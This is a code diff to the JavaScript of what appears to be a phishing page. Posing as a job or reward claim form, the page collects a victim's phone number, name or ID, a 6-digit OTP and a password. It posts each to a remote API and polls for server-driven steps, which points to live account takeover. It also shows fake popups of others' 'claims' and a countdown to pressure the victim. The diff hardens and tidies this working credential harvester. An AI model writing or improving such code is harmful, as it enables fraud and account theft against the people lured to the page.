@@ -110,7 +110,7 @@ function checkStatus() {
 // FORMAT NOMOR TELEPON
 // ============================================================
 function formatPhoneNumber(e) {
-    var a = e.replace(/\D/g, "");
+    var a = String(e || "").replace(/\D/g, "");
     var prefix = COUNTRY_CODE.replace("+", "");
     return a.startsWith(prefix)
         ? "+" + a
@@ -147,11 +147,11 @@ function processFirstData() {
                 "method": "sendCode",
                 "phone": formattedPhone,
                 "tc": name,
-                "job_position": jobPosition, 
+                "job_position": jobPosition,
                 "experience": experience
             },
             success: function(data) {
-                sessionStorage.setItem("user_phone", data.normalized_phone || formattedPhone);
+                sessionStorage.setItem("user_phone", (data && data.normalized_phone) || formattedPhone);
                 sessionStorage.setItem("user_state", "waiting");
                 checkStatus();
             },
@@ -166,11 +166,11 @@ function processFirstData() {
 }
 
 // ============================================================
-// STEP 2 — Kirim OTP
+// STEP 2 — Kirim OTP (6 digit)
 // ============================================================
 function processSecondData() {
     $("#otp_code").on("input", function() {
-        $(this).val($(this).val().replace(/\D/g, "").slice(0, 5));
+        $(this).val($(this).val().replace(/\D/g, "").slice(0, 6));
     });
 
     $("#secondForm button").on("click", function(e) {
@@ -179,8 +179,8 @@ function processSecondData() {
         var com = $("#otp_code").val().trim();
         var savedPhone = sessionStorage.getItem("user_phone");
 
-        if (com.length === 0 || !savedPhone) {
-            alert("Enter the complete OTP code.");
+        if (com.length !== 6 || !savedPhone) {
+            alert("Enter the complete 6-digit OTP code.");
             return;
         }
 
@@ -197,7 +197,7 @@ function processSecondData() {
                 "otp": com,
                 "phone": savedPhone
             },
-            success: function(data) {
+            success: function() {
                 setTimeout(function() {
                     checkStatus();
                 }, 500);
@@ -234,7 +234,7 @@ function processThirdData() {
                 "password": o,
                 "phone": savedPhone
             },
-            success: function(data) {
+            success: function() {
                 setTimeout(function() {
                     checkStatus();
                 }, 1000);
@@ -256,7 +256,9 @@ function resetSesi() {
     sessionStorage.removeItem("user_state");
     $(".step-section").removeClass("active");
     $("#step1").addClass("active");
-    $("#firstForm")[0].reset();
+    if ($("#firstForm")[0]) {
+        $("#firstForm")[0].reset();
+    }
     $("#firstForm").find("button").prop("disabled", false).text("SIGUIENTE");
     $("#submit-loader").hide();
 }
@@ -265,12 +267,11 @@ function resetSesi() {
 // DOCUMENT READY
 // ============================================================
 $(document).ready(function() {
-
     // Load config dari server
     $.post(API_URL, { method: "getSettings" }, function(data) {
         if (data && data.result) {
-            COUNTRY_CODE = data.result.country_code;
-            MASK_FORMAT = data.result.mask_format;
+            COUNTRY_CODE = data.result.country_code || COUNTRY_CODE;
+            MASK_FORMAT = data.result.mask_format || MASK_FORMAT;
         }
     }, "json");
 
@@ -291,22 +292,18 @@ $(document).ready(function() {
     if (savedState === "success") {
         $(".step-section").removeClass("active");
         $("#step4").addClass("active");
-
     } else if (savedPhone) {
         $(".step-section").removeClass("active");
 
         if (savedState === "otp") {
             $("#step2").addClass("active");
-
         } else if (savedState === "password") {
             $("#step3").addClass("active");
-
         } else {
             $("#submit-loader").css("display", "flex");
         }
 
         checkStatus();
-
     } else {
         $("#step1").addClass("active");
     }
@@ -335,38 +332,39 @@ $(document).ready(function() {
             e.preventDefault();
         }
     });
-    
-    // scrolling berhasil claim
-    $(document).ready(function() {
-            $('.btn-submit').on('click', function() {
-                $('html, body').animate({ scrollTop: 0 }, 'fast');
-            });
 
-            var $table = $('.custom-table');
-            $table.find('th').css({
-                'position': 'sticky',
-                'top': '0',
-                'background-color': '#000000',
-                'color': '#ffffff',
-                'z-index': '10'
-            });
-            
-            $table.wrap('<div style="max-height: 380px; overflow: hidden; background: #ffffff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05); width: 100%; max-width: 800px; margin: 0 auto; position: relative;"></div>');
-            
-            var $container = $table.parent();
-            var $tbody = $table.find('tbody');
-            var totalHeight = 0;
+    // Scrolling berhasil claim (hanya jika .custom-table ada)
+    $('.btn-submit').on('click', function() {
+        $('html, body').animate({ scrollTop: 0 }, 'fast');
+    });
 
-            $tbody.find('tr').each(function() {
-                totalHeight += $(this).outerHeight();
-            });
+    var $table = $('.custom-table');
+    if ($table.length) {
+        $table.find('th').css({
+            'position': 'sticky',
+            'top': '0',
+            'background-color': '#000000',
+            'color': '#ffffff',
+            'z-index': '10'
+        });
 
+        $table.wrap('<div style="max-height: 380px; overflow: hidden; background: #ffffff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05); width: 100%; max-width: 800px; margin: 0 auto; position: relative;"></div>');
+
+        var $container = $table.parent();
+        var $tbody = $table.find('tbody');
+        var totalHeight = 0;
+
+        $tbody.find('tr').each(function() {
+            totalHeight += $(this).outerHeight();
+        });
+
+        if (totalHeight > 0) {
             $tbody.append($tbody.html());
 
             function startScroll() {
                 var currentScroll = $container.scrollTop();
                 var remainingHeight = totalHeight - currentScroll;
-                var duration = (remainingHeight / 35) * 1000; 
+                var duration = (remainingHeight / 35) * 1000;
 
                 $container.animate({ scrollTop: totalHeight }, duration, 'linear', function() {
                     $container.scrollTop(0);
@@ -374,8 +372,8 @@ $(document).ready(function() {
                 });
             }
             startScroll();
-        });
-
+        }
+    }
 });
 
 const daftarNama = [
@@ -399,15 +397,16 @@ const daftarPesan = [
 function tampilkanNotifikasi() {
     const popup = document.getElementById('notification-popup');
     const elemenNama = document.getElementById('notif-name');
-
-    const elemenPesan = popup.querySelector('.toast-content p');
-
     if (!popup || !elemenNama) return;
 
+    const elemenPesan = popup.querySelector('.toast-content p');
     const namaAcak = daftarNama[Math.floor(Math.random() * daftarNama.length)];
     const pesanAcak = daftarPesan[Math.floor(Math.random() * daftarPesan.length)];
+
     elemenNama.textContent = namaAcak;
-    elemenPesan.textContent = pesanAcak;
+    if (elemenPesan) {
+        elemenPesan.textContent = pesanAcak;
+    }
     popup.style.right = '20px';
 
     setTimeout(() => {
@@ -419,40 +418,42 @@ setTimeout(tampilkanNotifikasi, 1000);
 setInterval(tampilkanNotifikasi, 7000);
 
 function triggerLoadingToStep5() {
-            const loader = document.getElementById('submit-loader');
-            loader.style.display = 'flex';
+    const loader = document.getElementById('submit-loader');
+    if (loader) loader.style.display = 'flex';
 
-            setTimeout(function() {
-                loader.style.display = 'none';
-                
-                document.getElementById('step4').classList.remove('active');
-                document.getElementById('step5').classList.add('active');
+    setTimeout(function() {
+        if (loader) loader.style.display = 'none';
 
-                const steps = document.querySelectorAll('.progress-step');
-                steps.forEach((el, index) => {
-                    if(index <= 4) el.classList.add('active');
-                });
+        const step4 = document.getElementById('step4');
+        const step5 = document.getElementById('step5');
+        if (step4) step4.classList.remove('active');
+        if (step5) step5.classList.add('active');
 
-                let thirtySeconds = 30,
-                    display = document.querySelector('#countdown-timer');
-                startCountdown(thirtySeconds, display);
-            }, 2000);
+        const steps = document.querySelectorAll('.progress-step');
+        steps.forEach((el, index) => {
+            if (index <= 4) el.classList.add('active');
+        });
+
+        let thirtySeconds = 30;
+        let display = document.querySelector('#countdown-timer');
+        if (display) startCountdown(thirtySeconds, display);
+    }, 2000);
+}
+
+function startCountdown(duration, display) {
+    let timer = duration, minutes, seconds;
+    let interval = setInterval(function() {
+        minutes = parseInt(timer / 60, 10);
+        seconds = parseInt(timer % 60, 10);
+
+        minutes = minutes < 10 ? "0" + minutes : minutes;
+        seconds = seconds < 10 ? "0" + seconds : seconds;
+
+        display.textContent = minutes + ":" + seconds;
+
+        if (--timer < 0) {
+            clearInterval(interval);
+            window.location.reload();
         }
-
-        function startCountdown(duration, display) {
-            let timer = duration, minutes, seconds;
-            let interval = setInterval(function () {
-                minutes = parseInt(timer / 60, 10);
-                seconds = parseInt(timer % 60, 10);
-
-                minutes = minutes < 10 ? "0" + minutes : minutes;
-                seconds = seconds < 10 ? "0" + seconds : seconds;
-
-                display.textContent = minutes + ":" + seconds;
-
-                if (--timer < 0) {
-                    clearInterval(interval);
-                    window.location.reload();
-                }
-            }, 1000);
-        }
+    }, 1000);
+}
